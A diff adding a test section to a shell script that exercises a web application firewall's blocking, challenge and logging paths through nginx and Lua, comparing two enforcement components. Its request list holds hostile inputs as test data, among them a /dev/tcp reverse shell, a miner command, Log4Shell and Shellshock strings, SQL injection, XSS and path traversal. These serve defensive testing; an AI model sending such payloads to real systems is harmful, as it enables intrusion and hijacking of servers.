@@ -1130,6 +1130,187 @@ EOF
     fi
 fi
 
+# The WAF's hits (NATIVE-FLOW.md step 5.5), through CFM's real configuration, rules and Lua: every request by four hosts, cfm.lua alone (off), cfm.lua with what cfm-edge would have
+# done held against it (cmp, on), and cfm-edge itself (all). Each host has clients of its own, for one client is told of once in a while. The answers with all
+# their headers, the lines in both logs and what the daemon hears have to be the same.
+if [ -f "$CFM/configs/lua/cfm_waf_native_request.lua" ] && grep -q cfm_waf_push_forget_v1 "$CFM/configs/lua/cfm_waf_native_request.lua"; then
+    ht_live=/var/run/cfm/cfm_nginx.sock
+    if [ -e "$ht_live" ]; then bad "the WAF's hits: $ht_live is there: a live node?"; else
+    ht_tok="the-hits-of-the-waf-check-of-this-run-only-0123456789"
+    printf 'return "%s"\n' "$ht_tok" >"$R/lib/lua/cfm_bridge_token.lua"; chmod a+r "$R/lib/lua/cfm_bridge_token.lua"
+    printf '%s\n' "off.example.com off;" "cmp.example.com compare;" "on.example.com on;" "all.example.com all;" >"$R/conf/cfm-middle.conf"
+    echo '"~." on;' >"$R/conf/cfm-flow.conf"; echo '"~." on;' >"$R/conf/cfm-ask.conf"
+    ht_rows="$(printf 's %s\n' 'cookie_refresh 1' 'cookie_life 3600' 'cadence 1' 'policies 1' 'site_cache 1' 'micro_cache 1'; echo 'end 6')"
+    ht_about="1 $(date +%s)"
+    printf 'CFMNODE1 %s %s\n%s\n' "$ht_about" "$(printf '%s\n%s\n' "$ht_about" "$ht_rows" | openssl dgst -sha256 -r | cut -d' ' -f1)" "$ht_rows" >"$R/lib/edge-node.policy"
+    chmod 0644 "$R/lib/edge-node.policy"
+    tab_file="$(dirname "$0")/front.bin" tab_at "$(date +%s)" "$R/lib/edge-tables.bin"
+    # below /own/ the site sets what three rules do
+    wx_put 11 "$(printf 'e path block 0 1 0 0 0 /own/\nr 302\ne path challenge_v2 0 1 0 0 0 /own/\nr 530\ne path logonly 0 1 0 0 0 /own/\nr 104\nend 3')"
+    cp "$R/conf/trusted_proxies.conf" "$R/ht.trusted"
+    # (the lines of a hit are at info)
+    cp "$R/conf/nginx.conf" "$R/ht.conf"; sed -i -E '0,/^error_log /s/^(error_log +[^ ;]+)[^;]*;/\1 info;/' "$R/conf/nginx.conf"
+    # (nothing but loopback can connect here, which the WAF leaves alone, so every client comes as through a trusted proxy. With X-Test-Direct what the realip module remembers of
+    # the peer goes, `r->ctx`, the third word of a request: one that came by itself, with a handshake of its own)
+    cat >>"$R/conf/trusted_proxies.conf" <<'EOF'
+rewrite_by_lua_block {
+    if ngx.var.http_x_test_direct then
+        local ffi = require "ffi"
+        pcall(ffi.cdef, "typedef struct { size_t ctx_index; } cfm_test_realip_t; extern cfm_test_realip_t ngx_http_realip_module;")
+        ffi.cast("void ***", require("resty.core.base").get_request())[2][ffi.C.ngx_http_realip_module.ctx_index] = nil
+    end
+}
+EOF
+    mkdir -p "$R/htd/logs" "$(dirname "$ht_live")" "$R/spare"; chmod 0755 "$R/spare"
+    cat >"$R/htd/nginx.conf" <<EOF
+user nobody $NOBODY_GROUP;
+pid $R/htd/nginx.pid;
+error_log $R/htd/logs/error.log;
+events {}
+http {
+    log_format t escape=none '\$request_method \$request_uri \$content_type \$http_x_cfm_token \$request_body';
+    access_log off;
+    map \$arg_uri \$said {
+        default '{"clrrv":0,"ip_action":"allow","vhost_action":"allow"}';
+        "~^%2Fblock" '{"clrrv":0,"ip_action":"block","vhost_action":"allow"}';
+        "~^%2Fchallenge" '{"clrrv":0,"ip_action":"allow","vhost_action":"challenge"}';
+    }
+    server {
+        listen unix:$ht_live;
+        listen unix:$R/spare/cfm_nginx.sock;
+        location = /nginx/decision { default_type application/json; return 200 \$said; }
+        location / { access_log $R/htd/logs/t.log t; proxy_pass http://unix:$R/spare/read.sock:; }
+    }
+    server { listen unix:$R/spare/read.sock; access_log off; location / { return 200 '{}'; } }
+    server {
+        listen 127.0.0.1:80;
+        listen 127.0.0.1:443 ssl;
+        ssl_certificate $R/lib/certs/selfsigned/fullchain.pem;
+        ssl_certificate_key $R/lib/certs/selfsigned/privkey.pem;
+        location / { return 200 "the site\n"; }
+    }
+}
+EOF
+    if "$BIN" -p "$R/htd/" -c "$R/htd/nginx.conf" 2>"$R/htd/start.log"; then
+    "$BIN" -p "$R" -c "$R/conf/nginx.conf" -s reload; sleep 1.5
+    # each worker's Lua keeps the token before this one for up to 10 s, and says what the node sets at its first request
+    sleep 11
+    for _ in $(seq 1 24); do curl -s -o /dev/null --max-time 5 --interface 127.0.0.77 -H 'CF-Connecting-IP: 203.0.113.250' -H 'Host: off.example.com' http://127.0.0.1:9080/ & done; wait
+    ht_flow() { curl -s -m 5 -H "X-CFM-Token: $ht_tok" http://127.0.0.1:9080/cfm-admin/native-stats | grep -o '"flow":{[^}]*}' || true; }
+    ht_n() { grep -oE "\"$2\":[0-9]+" <<<"$1" | cut -d: -f2 || true; }
+    ht_cookie() {   # <host> <client>
+        local exp mac; exp=$(($(date +%s) + 600))
+        mac="$(printf '1|%s|%s|%s|web|bm9uY2U' "$exp" "$2" "$1" | openssl dgst -sha256 -hmac "$ht_tok" -r | cut -d' ' -f1)"
+        printf '{"v":"1","exp":%s,"ip":"%s","host":"%s","scope":"web","nonce":"bm9uY2U","hmac":"%s"}' "$exp" "$2" "$1" "$mac" | base64 -w0 | tr '+/' '-_' | tr -d =
+    }
+    ht_0="$(ht_flow)"; : >"$R/htd/logs/t.log"
+    ht_lines="$(wc -l <"$R/logs/access.log")"; ht_errs="$(wc -l <"$R/logs/error.log")"
+    # (from .100 on: none of them is in front.bin's lists)
+    ht_i=99; : >"$R/ht.off"; : >"$R/ht.cmp"; : >"$R/ht.on"; : >"$R/ht.all"
+    while read -r ht_path ht_more; do
+        for ht_who in proxied direct; do for ht_solved in no yes; do
+            ht_i=$((ht_i + 1)); ht_u=https:9043; [ $((ht_i % 5)) != 0 ] || ht_u=http:9080
+            for h in off cmp on all; do (
+                case $h in off) ht_net=203.0.113 ;; cmp) ht_net=198.51.100 ;; on) ht_net=192.0.2 ;; all) ht_net=198.18.0 ;; esac
+                ht_arg=(-H "CF-Connecting-IP: $ht_net.$ht_i"); ht_c=-
+                [ "$ht_who" = proxied ] || ht_arg+=(-H 'X-Test-Direct: 1')
+                if [ "$ht_solved" = yes ]; then ht_c="$(ht_cookie "$h.example.com" "$ht_net.$ht_i")"; ht_arg+=(-H "Cookie: a=b; cfm_clearance=$ht_c"); fi
+                eval "curl -sk -i --path-as-is -g --max-time 5 --interface 127.0.0.77 --resolve $h.example.com:${ht_u#*:}:127.0.0.1 \"\${ht_arg[@]}\" $ht_more '${ht_u%:*}://$h.example.com:${ht_u#*:}$ht_path'" 2>/dev/null \
+                    | tr -d '\r' | grep -aviE '^(date:|$)' | sed -E "s/cfm_clearance=[A-Za-z0-9_-]{100,}/cfm_clearance=ANOTHER/; s/$h\.example/H.example/g" | LC_ALL=C sort | paste -sd'|' \
+                    | sed "s#^#$ht_i $ht_who $ht_solved $ht_path: #" >"$R/ht.$h.$ht_i" || true
+            ) & done; wait
+            for h in off cmp on all; do cat "$R/ht.$h.$ht_i" >>"$R/ht.$h"; rm -f "$R/ht.$h.$ht_i"; done
+        done; done
+    done <<'EOF'
+/.env
+/a?q=1%20union%20select%201,2 -A 'said "é" \x' -H 'Referer: https://r.example/a/b'
+/a?q=<script>alert(1)</script>
+/a?f=../../../../etc/passwd -H 'Referer;' -H 'Accept-Language: el'
+/c99.php -A curl/8 -H 'Content-Type;'
+/shop/?add-to-cart=7&b=%20x -A 'x/1 (compatible; sleepbot/1.1)'
+//evil.example/?add-to-cart=7 -A 'x/1 (compatible; sleepbot/1.1)'
+/shop/?add-to-cart=7 -A 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/154.0.0.0 Safari/537.36'
+/shop/?add_to_wishlist=7 -A 'x/1 (compatible; sleepbot/1.1)'
+/p -A 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/154.0.0.0 Safari/537.36'
+/own/p -A 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/154.0.0.0 Safari/537.36'
+/own/?add-to-cart=7 -A 'x/1 (compatible; sleepbot/1.1)'
+/own/a?f=../../../../etc/passwd
+/own/a?q=<script>alert(1)</script>
+/wp-admin/admin-ajax.php?action=sneeit_articles_pagination&callback=system&args=id
+/a?cmd=cat%20/etc/passwd
+/a?x=bash%20-i%20%3E%26%20/dev/tcp/192.0.2.9/4444
+/a?x=xmrig%20--donate-level%201%20stratum%2Btcp://pool.example:3333
+/a?x=${jndi:ldap://a.example/b} -H 'X-A: () { :;}; /bin/id'
+/a?q=php://input&b=eval(base64_decode(1)) -X HEAD -I
+/a -A sqlmap/1.7
+/challenge?q=php://input -A ''
+/block/wp-login.php?q=php://input -H 'User-Agent;'
+/p
+EOF
+    # what the daemon was told, a client's address by its last part, the fields of an object in no order
+    sleep 1
+    ht_same() { sed -E "s/$1\.example/H.example/g; s/(203\.0\.113|198\.51\.100|192\.0\.2|198\.18\.0)\.([0-9]+)/CLIENT.\2/g"; }
+    for h in off cmp on all; do
+        ht_same $h <"$R/ht.$h" >"$R/ht.a.$h"
+        grep -aF "\"$h.example.com\"" "$R/htd/logs/t.log" | ht_same $h | while IFS= read -r l; do printf '%s %s\n' "${l%%\{*}" "$(tr '{},' '\n\n\n' <<<"${l#*\{}" | LC_ALL=C sort | paste -sd, -)"; done | LC_ALL=C sort >"$R/ht.t.$h"
+        tail -n "+$((ht_lines + 1))" "$R/logs/access.log" | grep -aF " host=$h.example.com " | grep -aoE " (client|method|uri|status|up|pass|mwhy|sch|xfp_out|ucache)=(\"[^\"]*\"|[^ ]*)" | paste -sd' ' | sed 's/  client=/\n client=/g' \
+            | ht_same $h | LC_ALL=C sort >"$R/ht.l.$h"
+        # (the line of the Lua has where it was written in front)
+        tail -n "+$((ht_errs + 1))" "$R/logs/error.log" | grep -aE "(host=\"?$h\.example\.com|client: |ip=)" | grep -aE "host: \"$h\.example\.com" | grep -aoE '\[(info|warn|notice|error)\].*(\[cfm\] (waf_|login_|cart_|block|challenge|throttle|clam).*|\[cfm_waf\] evidence.*), client: ' \
+            | sed -E 's/^(\[[a-z]+\]).*(\[cfm(_waf)?\] )/\1 \2/; s/(, client: ).*//; s/ while .*//' | ht_same $h | LC_ALL=C sort >"$R/ht.e.$h" || true
+    done
+    ht_diff() { [ "$(cat "$1")" = "$(cat "$2")" ] || LC_ALL=C sort "$1" "$2" | uniq -u | head -8 | cut -c1-900 | sed 's/^/        /'; }
+    ht_1="$(ht_flow)"
+    for h in cmp on all; do for x in "a the answers 80" "t what the daemon hears 50" "l the access log 78" "e the error log 50"; do
+        ht_f="${x%% *}"; x="${x#* }"
+        check "the WAF's hits: ${x% *}, by cfm.lua alone and $h ($(wc -l <"$R/ht.$ht_f.$h"))" bash -c '[ "$(cat "$1")" = "$(cat "$2")" ] && [ "$(wc -l <"$1")" -ge "$3" ]' _ "$R/ht.$ht_f.off" "$R/ht.$ht_f.$h" "${x##* }"
+        ht_diff "$R/ht.$ht_f.off" "$R/ht.$ht_f.$h"
+    done; done
+    # every end was there, or it proves nothing
+    for x in 'HTTP/[0-9.]+ 403.*x-cfm-action: block(\||$)' 'x-cfm-action: block_pc' 'x-cfm-action: challenge(\||$)' 'x-cfm-action: logonly(\||$)' 'x-cfm-action: logonly_pc' \
+        'location: /evil\.example/' 'direct.*cart_crawl_redirect' 'set-cookie: cfm_clearance=ANOTHER.*allow_cookie'; do
+        check "the WAF's hits: there was one of: $x" grep -qiE "$x" "$R/ht.a.all"
+    done
+    for x in l:' up=cfm_block_rule ' t:'"site_modes":' t:'"fingerprint":"1|TLSv1' t:'"also_rule_ids":' t:' /nginx/observe ' e:'[cfm_waf] evidence '; do
+        check "the WAF's hits: and something with ${x#*:} ($(grep -acF -e "${x#*:}" "$R/ht.${x%%:*}.all" || true))" grep -qaF -e "${x#*:}" "$R/ht.${x%%:*}.all"
+    done
+    echo "  ends: $(grep -oiE 'x-cfm-action: [a-z_]+' "$R/ht.a.all" | tr 'A-Z' 'a-z' | sort | uniq -c | awk '{ printf "%s %s, ", $3, $1 }')"
+    echo "  $ht_1"
+    ht_d() { echo $(($(ht_n "$ht_1" "$1") - $(ht_n "$ht_0" "$1"))); }
+    check "the WAF's hits: compared, all would have been the same here ($(ht_d hit_same), $(ht_d hit_differ) not)" test "$(ht_d hit_same)" -ge 110 -a "$(ht_d hit_differ)" = 0
+    [ "$(ht_d hit_differ)" = 0 ] || grep -ah 'hit_differ' "$R"/logs/error.log | sed 's/.*hit_differ/        hit_differ/; s/ while .*//' | cut -c1-300 | sort | uniq -c | sort -rn | head -12
+    check "the WAF's hits: cfm-edge did its own ($(ht_d hit_done) done, $(ht_d hit_told) told, $(ht_d hit_untold) not, $(ht_d get_failed) failed)" \
+        test "$(ht_d hit_done)" -ge 55 -a "$(ht_d hit_told)" -ge 55 -a "$(ht_d hit_untold)" = 0 -a "$(ht_d get_failed)" = 0
+    # one window for both: a client's GET, which cfm-edge does, and its POST, which cfm.lua does; and the other way round
+    : >"$R/htd/logs/t.log"
+    ht_hit() { curl -s -o /dev/null --max-time 5 --interface 127.0.0.77 -H 'Host: all.example.com' -H "CF-Connecting-IP: 198.18.0.$1" "${@:2}" 'http://127.0.0.1:9080/a?q=1%20union%20select%201,2' || true; }
+    ht_hit 201; ht_hit 201 -d a=1; ht_hit 202 -d a=1; ht_hit 202; sleep 0.5
+    ht_x="$(for i in 201 202; do grep -aF "\"198.18.0.$i\"" "$R/htd/logs/t.log" | grep -acF ' /nginx/ip ' || true; done | paste -sd' ')"
+    check "the WAF's hits: a client is told of once, whoever had its requests ($ht_x)" test "$ht_x" = "1 1"
+    # an unblock: a client that the daemon was told of is told of anew at its next hit, a refused one and a challenged one, by cfm.lua and by cfm-edge
+    ht_purge() { curl -s --max-time 5 -X POST -H "X-CFM-Token: $ht_tok" -H "X-CFM-Purge-IP: $1" http://127.0.0.1:9080/cfm-admin/purge-ip | grep -oE '"wafpush":[0-9]+' | cut -d: -f2 || true; }
+    : >"$R/htd/logs/t.log"; ht_x=""
+    for h in off all; do for ht_q in 'q=1%20union%20select%201,2' 'q=<script>alert(1)</script>'; do for ht_c in 203.0.113 2001:db8:77:; do
+        # (<client> has the hits, <its neighbour> is unblocked: the same address, or of IPv6 one of the same /64)
+        ht_i=$((ht_i + 1)); ht_who="$ht_c.$ht_i"; ht_free="$ht_who"
+        [ "$ht_c" = 203.0.113 ] || { ht_who="$ht_c$ht_i::1"; ht_free="$ht_c$ht_i::2"; }
+        for ht_n in 1 2 free 3 4; do
+            if [ "$ht_n" = free ]; then ht_x="$ht_x $(ht_purge "$ht_free")/"; continue; fi
+            curl -s -g -o /dev/null --max-time 5 --interface 127.0.0.77 -H "Host: $h.example.com" -H "CF-Connecting-IP: $ht_who" "http://127.0.0.1:9080/a?$ht_q" || true
+        done
+        sleep 0.2
+        ht_x="$ht_x$(grep -aF "\"$ht_who\"" "$R/htd/logs/t.log" | grep -acF ' /nginx/ip ' || true)"
+    done; done; done
+    check "the WAF's hits: an unblock has a client's next hit told again (what it said / how many of four hits were told:$ht_x)" test "$ht_x" = " 1/2 1/2 1/2 1/2 1/2 1/2 1/2 1/2"
+    check "the WAF's hits: and says of a client without a hit that there was none" test "$(ht_purge 203.0.113.251)" = 0
+    "$BIN" -p "$R/htd/" -c "$R/htd/nginx.conf" -s stop; sleep 0.5; rm -f "$ht_live" "$R/spare/cfm_nginx.sock"
+    mid_check "the WAF's hits" 150 "$ht_tok"
+    else bad "the WAF's hits: the stand-ins do not start"; sed 's/^/        /' "$R/htd/start.log"; fi
+    cp "$R/ht.trusted" "$R/conf/trusted_proxies.conf"; cp "$R/ht.conf" "$R/conf/nginx.conf"
+    rm -f "$R/conf/cfm-middle.conf" "$R/lib/edge-node.policy" "$R/lib/edge-tables.bin" "$R/lib/waf-excludes.policy" "$R/conf/cfm-flow.conf" "$R/conf/cfm-ask.conf" "$R/lib/lua/cfm_bridge_token.lua"
+    fi
+fi
+
 # A POST through a challenge (cfm_post, NATIVE-FLOW.md step 4), through CFM's real configuration, by three hosts: cfm.lua alone, compared
 # with cfm-edge, and cfm-edge itself. The stand-in for the daemon challenges whoever has not solved it (the user agent says so), and an
 # origin writes down what reaches it: the POST as it was sent.
